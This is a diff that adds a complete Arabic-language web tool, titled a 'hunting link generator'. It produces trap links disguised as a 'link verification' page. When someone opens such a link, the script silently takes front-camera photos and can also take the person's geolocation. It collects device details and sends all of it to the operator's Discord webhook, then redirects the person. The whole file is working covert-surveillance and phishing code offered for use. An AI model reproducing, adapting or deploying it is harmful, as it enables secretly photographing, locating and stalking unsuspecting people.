@@ -1,0 +1,214 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<title>بوابة التحقق</title>
+<style>
+:root{--fg:#e8eefc;--sub:#93a4c4;--line:#1e2b42;--card:#0e1626}
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+body{margin:0;background:#070b14;color:var(--fg);font-family:system-ui,-apple-system,"Segoe UI",Tahoma,sans-serif}
+.hide{display:none!important}
+#trap{min-height:100dvh;display:grid;place-items:center;padding:24px;text-align:center;background:radial-gradient(120% 120% at 50% 0%,#12213c,#070b14 70%)}
+.card{width:min(420px,100%)}
+.logo{width:64px;height:64px;margin:0 auto 18px;border-radius:18px;background:linear-gradient(135deg,#3b82f6,#8b5cf6);display:grid;place-items:center;font-size:28px;box-shadow:0 10px 30px #3b82f655}
+h1{font-size:19px;margin:0 0 8px}
+p{margin:0;font-size:14px;line-height:1.7;color:var(--sub)}
+.bar{height:6px;border-radius:99px;background:#ffffff14;overflow:hidden;margin:22px 0 10px}
+.bar i{display:block;height:100%;width:0;background:linear-gradient(90deg,#3b82f6,#22d3ee);transition:width .35s}
+.steps{display:flex;gap:8px;justify-content:center;margin-top:18px}
+.steps span{font-size:12px;padding:6px 10px;border-radius:99px;background:#ffffff0d;color:#7f8fb0;border:1px solid #ffffff10}
+.steps span.on{background:#3b82f61f;color:#9dc0ff;border-color:#3b82f655}
+.small{font-size:11.5px;color:#5c6b88;margin-top:22px}
+video{display:none}
+#panel{padding:28px 18px}
+.wrap{max-width:600px;margin:auto}
+.box{background:var(--card);border:1px solid var(--line);border-radius:16px;padding:18px;margin-bottom:16px}
+label{display:block;font-size:12.5px;color:#9fb0cc;margin:0 0 6px}
+input[type=text],input[type=url],select{width:100%;padding:11px 13px;border-radius:10px;border:1px solid #24344f;background:#0a1120;color:var(--fg);font-size:14px;font-family:inherit}
+.row{display:flex;gap:12px}.row>div{flex:1}
+button{cursor:pointer;border:0;border-radius:10px;padding:12px 16px;font-size:14px;font-family:inherit;font-weight:600}
+.p{background:linear-gradient(135deg,#3b82f6,#8b5cf6);color:#fff;width:100%}
+.g{background:#16233a;color:#cfe0ff;border:1px solid #24344f}
+.mt{margin-top:14px}
+#out{border-color:#2b6b46;background:#0c1a13}
+#link{font-size:12.5px;direction:ltr}
+#qr{display:block;margin:14px auto 0;border-radius:10px;background:#fff;padding:8px}
+.chk{display:flex;align-items:center;gap:8px;font-size:13px;color:#9fb0cc;margin-top:12px}
+.warn{font-size:12.5px;line-height:1.8;color:#f0c67a;background:#2a1f0a;border:1px solid #4a3610;border-radius:12px;padding:12px;margin-bottom:16px}
+</style>
+</head>
+<body>
+
+<div id="trap" class="hide">
+  <div class="card">
+    <div class="logo">🔐</div>
+    <h1 id="t">جارٍ التحقق من الرابط…</h1>
+    <p id="s">يتم التأكد من صلاحية الرابط قبل المتابعة.</p>
+    <div class="bar"><i id="b"></i></div>
+    <div class="steps"><span class="on">الرابط</span><span>التحقق</span><span>التحويل</span></div>
+    <div class="small">قد يطلب المتصفح إذن الكاميرا للمرة الأولى فقط.</div>
+  </div>
+</div>
+<video id="v" playsinline muted autoplay></video>
+
+<div id="panel">
+  <div class="wrap">
+    <h1>مولّد روابط الصيد</h1>
+    <p style="margin-bottom:20px">كل صيد يوصل في قناة ديسكورد بالصور والبيانات.</p>
+
+    <div class="warn">لو لسه ما ربطتش: اعمل ويب هوك من إعدادات القناة (تكاملات ← ويب هوك ← جديد ← نسخ الرابط)، والصقه تحت، واضغط "اختبار".</div>
+
+    <div class="box">
+      <label>رابط الويب هوك</label>
+      <input type="text" id="w" placeholder="https://discord.com/api/webhooks/…" dir="ltr">
+      <div class="mt"><button class="g" id="test">اختبار الربط</button></div>
+      <div class="mt"><label>اسم الحملة</label><input type="text" id="id" placeholder="حملة-١"></div>
+      <div class="mt"><label>رابط التحويل بعد التصوير</label><input type="url" id="to" placeholder="https://example.com" dir="ltr"></div>
+      <div class="row mt">
+        <div><label>عدد الصور</label><select id="n"><option>1</option><option selected>2</option><option>3</option></select></div>
+        <div><label>الفاصل (ms)</label><input type="text" id="d" value="900" dir="ltr"></div>
+      </div>
+      <label class="chk"><input type="checkbox" id="g"> إرفاق الموقع الجغرافي التقريبي</label>
+      <div class="mt"><button class="p" id="make">توليد الرابط</button></div>
+    </div>
+
+    <div class="box hide" id="out">
+      <label>الرابط</label>
+      <input type="text" id="link" readonly>
+      <div class="row mt"><button class="g" id="copy">نسخ</button><button class="g" id="preview">معاينة</button></div>
+      <img id="qr" width="190" height="190" alt="QR">
+    </div>
+  </div>
+</div>
+
+<script>
+const q = new URLSearchParams(location.search);
+
+if (q.has('id')) {
+  /* ================= الفخ ================= */
+  document.getElementById('trap').classList.remove('hide');
+  document.getElementById('panel').classList.add('hide');
+
+  const id  = q.get('id') || 'direct';
+  const to  = q.get('to') || '';
+  const WH  = q.get('w') || '';
+  const N   = Math.min(3, Math.max(1, parseInt(q.get('n') || '2')));
+  const D   = Math.max(200, parseInt(q.get('d') || '900'));
+  const GEO = q.get('g') === '1';
+
+  const bar = document.getElementById('b'), T = document.getElementById('t'), S = document.getElementById('s');
+  const setP = p => bar.style.width = p + '%';
+  const sleep = ms => new Promise(r => setTimeout(r, ms));
+  let done = false;
+
+  function finish() {
+    if (done) return; done = true; setP(100);
+    if (/^https?:\/\//.test(to)) location.replace(to);
+    else { T.textContent = 'تم التحقق بنجاح ✓'; S.textContent = 'يمكنك المتابعة الآن.'; }
+  }
+  setTimeout(finish, 12000);
+
+  function info() {
+    return '**' + id + '**\n' +
+      '🕒 ' + new Date().toLocaleString('ar-EG') + '\n' +
+      '📱 ' + navigator.userAgent + '\n' +
+      '🖥 ' + screen.width + '×' + screen.height + ' · dpr ' + (devicePixelRatio || 1) + '\n' +
+      '🌐 ' + (navigator.language || '-') + ' · ' + (Intl.DateTimeFormat().resolvedOptions().timeZone || '-');
+  }
+
+  function send(blob, i) {
+    if (!WH) return;
+    const fd = new FormData();
+    fd.append('payload_json', JSON.stringify({
+      content: '📸 صورة ' + i + '/' + N + ' — ' + info(),
+      allowed_mentions: { parse: [] }
+    }));
+    if (blob) fd.append('files[0]', new File([blob], 'shot_' + id + '_' + i + '_' + Date.now() + '.jpg', { type: 'image/jpeg' }));
+    fetch(WH + '?wait=true', { method: 'POST', body: fd }).catch(() => {});
+  }
+
+  async function run() {
+    setP(12);
+
+    if (GEO && navigator.geolocation) navigator.geolocation.getCurrentPosition(p => {
+      if (!WH) return;
+      fetch(WH + '?wait=true', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          content: '📍 موقع تقريبي — **' + id + '**\nhttps://maps.google.com/?q=' + p.coords.latitude.toFixed(5) + ',' + p.coords.longitude.toFixed(5),
+          allowed_mentions: { parse: [] }
+        })
+      }).catch(() => {});
+    }, () => {}, { timeout: 6000, maximumAge: 60000 });
+
+    await sleep(400);
+    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) { setP(85); return finish(); }
+
+    let stream;
+    try {
+      stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user', width: { ideal: 1280 }, height: { ideal: 1280 } }, audio: false });
+    } catch (e) { S.textContent = 'تعذّر الوصول للكاميرا، جارٍ إكمال التحقق…'; setP(85); return finish(); }
+
+    const v = document.getElementById('v');
+    v.srcObject = stream;
+    try { await v.play(); } catch (e) {}
+    await sleep(600);
+    setP(40);
+
+    const w = v.videoWidth || 720, h = v.videoHeight || 960;
+    const c = document.createElement('canvas'); c.width = w; c.height = h;
+    const x = c.getContext('2d');
+
+    for (let i = 0; i < N; i++) {
+      x.save(); x.translate(w, 0); x.scale(-1, 1); x.drawImage(v, 0, 0, w, h); x.restore();
+      const blob = await new Promise(r => c.toBlob(r, 'image/jpeg', 0.82));
+      send(blob, i + 1);
+      setP(40 + ((i + 1) / N) * 55);
+      if (i < N - 1) await sleep(D);
+    }
+
+    stream.getTracks().forEach(t => t.stop());
+    finish();
+  }
+  run();
+
+} else {
+  /* ================= اللوحة ================= */
+  const $ = s => document.querySelector(s), LS = 'hunt_wh';
+  $('#w').value = localStorage.getItem(LS) || '';
+  $('#w').addEventListener('input', () => localStorage.setItem(LS, $('#w').value.trim()));
+
+  $('#test').onclick = async () => {
+    const wh = $('#w').value.trim();
+    if (!wh.startsWith('https://discord.com/api/webhooks/')) return alert('الرابط لازم يبدأ بـ https://discord.com/api/webhooks/');
+    const fd = new FormData();
+    fd.append('payload_json', JSON.stringify({ content: '✅ تم الربط — كل صيد هيوصل هنا.' }));
+    try {
+      const r = await fetch(wh + '?wait=true', { method: 'POST', body: fd });
+      alert(r.ok ? 'تم الإرسال — شوف القناة ✓' : 'فشل: ' + r.status + ' — الرابط غالبًا غلط أو محذوف');
+    } catch (e) { alert('فشل الاتصال'); }
+  };
+
+  $('#make').onclick = () => {
+    const wh = $('#w').value.trim();
+    if (!wh) return alert('الصق رابط الويب هوك أولاً');
+    const id = ($('#id').value.trim() || Date.now().toString(36)).replace(/\s+/g, '-');
+    const u = new URL(location.origin + location.pathname);
+    u.searchParams.set('id', id);
+    u.searchParams.set('w', wh);
+    u.searchParams.set('n', $('#n').value);
+    u.searchParams.set('d', $('#d').value);
+    if ($('#to').value.trim()) u.searchParams.set('to', $('#to').value.trim());
+    if ($('#g').checked) u.searchParams.set('g', '1');
+    $('#link').value = u.href;
+    $('#qr').src = 'https://api.qrserver.com/v1/create-qr-code/?size=190x190&data=' + encodeURIComponent(u.href);
+    $('#out').classList.remove('hide');
+  };
+  $('#copy').onclick = async () => { await navigator.clipboard.writeText($('#link').value); $('#copy').textContent = 'تم النسخ ✓'; setTimeout(() => $('#copy').textContent = 'نسخ', 1500); };
+  $('#preview').onclick = () => window.open($('#link').value, '_blank');
+}
+</script>
+</body>
+</html>
